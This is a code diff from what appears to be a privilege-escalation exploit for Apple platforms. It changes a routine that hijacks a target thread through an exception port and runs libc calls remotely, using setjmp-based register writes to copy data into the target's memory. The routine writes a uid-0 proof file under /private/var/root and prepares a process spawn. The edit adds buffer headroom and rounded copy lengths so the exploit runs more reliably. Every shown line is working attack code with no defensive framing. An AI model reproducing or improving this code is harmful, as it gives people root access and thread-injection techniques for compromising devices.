@@ -743,7 +743,7 @@ static BOOL RCDuoRunRootProof(RCDuoAddressSpace* space, uint64_t targetThread, u
     if (!getuidFn || !geteuidFn || !openFn || !writeFn || !closeFn || !mallocFn || !setjmpFn)
         return RCFail(error, 164, @"root proof libc symbols were unavailable");
 
-    enum { RCProofStringCapacity = 0x280, RCProofRegisterCount = 10, RCProofChunkSize = RCProofRegisterCount * sizeof(uint64_t) };
+    enum { RCProofStringCapacity = 0x280, RCProofJmpHeadroom = 0x200, RCProofRegisterCount = 10, RCProofChunkSize = RCProofRegisterCount * sizeof(uint64_t) };
     char strings[RCProofStringCapacity] = {0};
     size_t length = 0, pathOffset = 0, messageOffset = 0;
     const char* path = "/private/var/root/rc_uid0_proof.txt";
@@ -753,13 +753,14 @@ static BOOL RCDuoRunRootProof(RCDuoAddressSpace* space, uint64_t targetThread, u
         return RCFail(error, 166, @"root proof string table is too large");
     size_t messageLength = strlen(message);
 
-    uint64_t arguments[8] = {RCProofStringCapacity};
+    uint64_t arguments[8] = {RCProofStringCapacity + RCProofJmpHeadroom};
     uint64_t buffer = 0;
     if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, mallocFn, arguments, 1, NULL, 0, &buffer, error, @"root-malloc") || !buffer)
         return NO;
-    for (size_t offset = 0; offset < length; offset += RCProofChunkSize) {
+    size_t copyLength = (length + RCProofChunkSize - 1) & ~(size_t)(RCProofChunkSize - 1);
+    for (size_t offset = 0; offset < copyLength; offset += RCProofChunkSize) {
         uint64_t savedRegisters[RCProofRegisterCount] = {0};
-        size_t amount = MIN(sizeof(savedRegisters), length - offset);
+        size_t amount = MIN(sizeof(savedRegisters), length > offset ? length - offset : 0);
         memcpy(savedRegisters, strings + offset, amount);
         arguments[0] = buffer + offset;
         if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setjmpFn, arguments, 1, savedRegisters, RCProofRegisterCount, NULL, error, @"root-copy"))
@@ -824,7 +825,7 @@ static BOOL RCDuoRunRootProof(RCDuoAddressSpace* space, uint64_t targetThread, u
     uint64_t* argvTable = (uint64_t*)(void*)(spawnImage + argvOff);
     uint64_t* envpTable = (uint64_t*)(void*)(spawnImage + envpOff);
     uint64_t remoteBuffer = 0;
-    arguments[0] = spawnAllocSize;
+    arguments[0] = spawnAllocSize + RCProofJmpHeadroom;
     if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, mallocFn, arguments, 1, NULL, 0, &remoteBuffer, error, @"spawn-malloc") || !remoteBuffer) {
         free(spawnImage);
         return NO;
